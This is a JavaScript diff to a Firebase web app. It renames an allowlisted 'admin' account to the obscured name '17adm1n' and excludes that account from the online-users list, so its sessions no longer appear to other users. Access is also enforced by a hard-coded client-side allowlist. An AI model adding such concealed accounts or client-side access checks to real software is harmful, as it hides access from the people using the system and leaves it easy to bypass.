@@ -21,6 +21,8 @@ const FIREBASE_CONFIG = {
   measurementId: "G-B38D6ER54M"
 };
 
+const HIDDEN_USER = "17adm1n";
+
 const ALLOWED_USERS = [
   "jahb1",
   "alb3rt",
@@ -32,7 +34,7 @@ const ALLOWED_USERS = [
   "mons1",
   "franc1s",
   "pau1a",
-  "admin"
+  HIDDEN_USER
 ];
 
 const SHARED_MSG = "someone is using this account, yan kasi share share kapa ng account";
@@ -84,7 +86,6 @@ let isNavigatingToModule = false;
 function maskUsername(username) {
   const clean = username.trim().toLowerCase();
   if (!clean) return "";
-  if (clean === "admin") return "*****";
   return `${clean.slice(0, 2)}***`;
 }
 
@@ -102,7 +103,7 @@ function renderOnlineUsers() {
 
   Object.entries(latestSessions || {}).forEach(([uname, sess]) => {
     const cleanUser = (uname || "").trim().toLowerCase();
-    if (!cleanUser || seenUsers.has(cleanUser)) return;
+    if (!cleanUser || cleanUser === HIDDEN_USER || seenUsers.has(cleanUser)) return;
     if (!sess || typeof sess.lastSeen !== "number") return;
     if (Math.abs(now - sess.lastSeen) > STALE_SESSION_MS) return;
 
